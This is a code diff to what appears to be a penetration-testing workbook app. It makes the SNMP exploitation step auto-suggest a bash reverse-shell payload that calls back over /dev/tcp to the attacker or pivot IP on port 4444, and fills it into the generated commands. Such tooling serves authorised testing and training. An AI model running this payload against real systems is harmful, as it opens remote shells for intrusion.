@@ -1023,8 +1023,9 @@ function sub(text,cred,item,opts){
   if(baseId(item?.id)==='v6-exp-snmp'&&typeof w.snmpCommunity==='string'&&w.snmpCommunity){
     out=out.replace(/'?<COMMUNITY>'?/g,()=>shellQuoteSnmpCommunity(w.snmpCommunity));
   }
-  if(baseId(item?.id)==='v6-exp-snmp'&&typeof w.snmpPayload==='string'&&w.snmpPayload){
-    out=out.replace(/<REVSHELL>/g,()=>w.snmpPayload.replaceAll("'", "'\\''"));
+  const snmpPayload=(w.snmpPayload||snmpSuggestedPayload(w));
+  if(baseId(item?.id)==='v6-exp-snmp'&&snmpPayload){
+    out=out.replace(/<REVSHELL>/g,()=>snmpPayload.replaceAll("'", "'\\''"));
   }
   return out;
 }
@@ -1517,6 +1518,10 @@ const PHASE_BANNERS={
     prereqGo:['Standalone: Service Enumeration','← Service Enumeration']},
 };
 function shellQuoteSnmpCommunity(value){return "'"+value.replaceAll("'", "'\\''")+"'"}
+function snmpSuggestedPayload(w){
+  const address=pivotEnabled(w)?(w.callbackIp||'').trim():(w.attacker||'').trim();
+  return validWorkbookIPv4(address)?'bash -i >& /dev/tcp/'+address+'/4444 0>&1':'';
+}
 function snmpInventoryPanel(w,item){
   const panel=el('div',null,'snmp-inventory');
   const label=el('label','Known SNMP community string ');
@@ -1532,9 +1537,9 @@ function snmpInventoryPanel(w,item){
   payload.type='text';
   payload.autocomplete='off';
   payload.placeholder='Command to run if write access works';
-  payload.value=w.snmpPayload||'';
+  payload.value=w.snmpPayload||snmpSuggestedPayload(w);
   payloadLabel.append(payload);
-  panel.append(label,payloadLabel,el('p','Saved for this box and filled into the commands below.'));
+  panel.append(label,payloadLabel,el('p','Payload uses the callback IP when pivoting, otherwise the attacker IP, on port 4444. Edit it if needed.'));
   const buttons=[];
   const previews=[];
   const quote=shellQuoteSnmpCommunity;
